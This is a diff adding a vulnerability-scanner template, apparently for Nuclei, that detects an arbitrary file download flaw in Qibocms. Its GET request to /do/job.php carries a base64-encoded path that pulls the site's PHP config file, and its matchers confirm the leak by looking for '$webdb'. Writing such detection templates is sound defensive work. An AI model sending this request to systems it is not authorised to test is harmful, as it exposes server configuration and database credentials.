@@ -1,0 +1,33 @@
+id: qibocms-file-download
+name: Qibocms - Arbitrary File Download
+author: theabhinavgaur
+severity: high
+description: Qibocms is vulnerable to arbitrary file download vulnerability.
+tags:
+- qibocms
+- lfr
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-200
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /do/job.php?job=download&url=ZGF0YS9jb25maWcucGg8
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - <?php
+    - $webdb
+  - type: word
+    part: header
+    words:
+    - filename=config
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
